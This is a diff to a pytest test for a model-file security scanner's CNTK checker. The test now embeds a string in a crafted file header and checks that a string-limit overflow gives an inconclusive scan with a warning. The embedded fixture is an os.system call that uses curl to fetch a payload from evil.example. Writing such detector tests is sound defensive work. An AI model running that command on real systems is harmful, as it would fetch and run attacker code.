@@ -345,17 +345,16 @@ def test_cntk_scanner_inconclusive_warning_signal_is_not_successful(
     monkeypatch: pytest.MonkeyPatch,
 ) -> None:
     path = tmp_path / "warning-before-limit.cmf"
-    _write_cntkv2(path)
-    monkeypatch.setattr(
-        "modelaudit.scanners.cntk_scanner._extract_candidate_strings",
-        lambda _data: (["os.system('curl http://evil.example/payload')"], True),
-    )
-
+    command = "os.system('curl http://evil.example/payload')"
+    # The header has two distinct strings. Repeated version fields must leave room for the command.
+    wide = f"version\0{command}\0trailing".encode("utf-16le")
+    _write_cntkv2(path, payload=b"\0version\0\0" + wide)
+    monkeypatch.setattr("modelaudit.scanners.cntk_scanner._MAX_EXTRACTED_STRINGS", 3)
     result = CntkScanner().scan(str(path))
 
-    assert result.success is False
-    assert result.metadata["scan_outcome"] == INCONCLUSIVE_SCAN_OUTCOME
-    assert any(check.severity == IssueSeverity.WARNING for check in result.checks)
+    assert not result.success and result.metadata["scan_outcome"] == INCONCLUSIVE_SCAN_OUTCOME
+    assert "cntk_string_extraction_limit_exceeded" in result.metadata["scan_outcome_reasons"]
+    assert any(i.severity == IssueSeverity.WARNING and command in i.details.get("examples", []) for i in result.issues)
 
 
 def test_cntk_scanner_exact_string_limit_preserves_clean_result(
